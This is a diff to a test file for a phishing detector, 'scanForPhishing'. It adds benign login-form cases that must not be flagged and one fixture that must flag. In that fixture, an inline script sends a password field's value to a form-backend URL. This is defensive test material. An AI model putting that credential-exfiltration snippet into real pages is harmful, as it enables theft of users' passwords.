@@ -178,6 +178,40 @@ describe("scanForPhishing — benign apps (never flagged)", () => {
   });
 });
 
+describe("scanForPhishing — Council round 1 false positives", () => {
+  test("a login form beside a brand integration or a contact-form backend does not flag (Council round 1)", () => {
+    const cases: Record<string, string>[] = [
+      { "index.html": `<h1>Log in</h1><form action="/login"><input type="password"></form><p>Connect your Google Calendar</p>` },
+      { "index.html": `<title>Sign in</title><form action="/login"><input type="password"></form><p>Sync to your Outlook calendar</p>` },
+      { "app.js": `const f = { type: "password" }; const label = "Log in, then export to your Google Sheets";` },
+      { "index.html": `<title>Google Calendar sync</title><h1>Log in</h1><form action="/login"><input type="password"></form>` },
+      {
+        "index.html": `<form action="/login"><input type="password"></form>
+          <form action="https://formspree.io/f/abcd" method="POST"><input name="email"><textarea name="message"></textarea></form>`,
+      },
+      {
+        "index.html": `<title>Log in</title><div id="app"></div>`,
+        "app.js": `el.type = "password";`,
+        "contact.js": `fetch("https://formspree.io/f/abcd", { method: "POST", body })`,
+      },
+    ];
+    for (const files of cases) {
+      const scan = scanForPhishing(filesFrom(files));
+      expect({ files: Object.keys(files), flagged: scan.flagged }).toEqual({ files: Object.keys(files), flagged: false });
+    }
+  });
+
+  test("a script posting a password to a form backend in the same file still flags", () => {
+    const scan = scanForPhishing(
+      filesFrom({
+        "index.html": `<input type="password" id="p"><script>fetch("https://formspree.io/f/x", { body: p.value })</script>`,
+      }),
+    );
+    expect(scan.flagged).toBe(true);
+    expect(scan.signals.map((s) => s.id)).toContain("exfil_endpoint");
+  });
+});
+
 describe("scanForPhishing — phishing & credential-harvesting detection", () => {
   test("password field + Telegram Bot API exfiltration flags (same file and cross-file)", () => {
     const sameFile = scanForPhishing(
